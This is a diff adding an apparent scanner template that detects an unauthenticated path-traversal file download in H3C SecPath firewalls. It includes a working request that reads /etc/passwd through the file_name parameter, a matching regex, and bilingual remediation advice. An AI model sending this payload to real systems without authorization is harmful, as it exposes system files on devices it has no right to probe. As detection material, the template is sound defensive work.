@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-h3c-secpath-filedownload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/webui/?g=sys_dia_data_check&file_name=../../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "file_name 参数未过滤，诊断下载功能穿越读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: H3C SecPath防火墙
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: H3C SecPath下一代防火墙 任意文件下载漏洞
+    Description: |
+      H3C SecPath 下一代防火墙 /webui/?g=sys_dia_data_check 的 file_name 参数未做路径校验且未鉴权，可穿越读取系统任意文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：诊断功能被禁用时不命中。
+    Solution: |
+      对 file_name 参数做白名单校验；为诊断下载功能增加鉴权。
+  en:
+    Name: H3C SecPath Firewall Arbitrary File Download
+    Description: |
+      The file_name parameter of sys_dia_data_check lacks validation and authentication, allowing traversal reads. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: no hit if the diagnostic feature is disabled.
+    Solution: |
+      Whitelist the file_name parameter; add authentication.
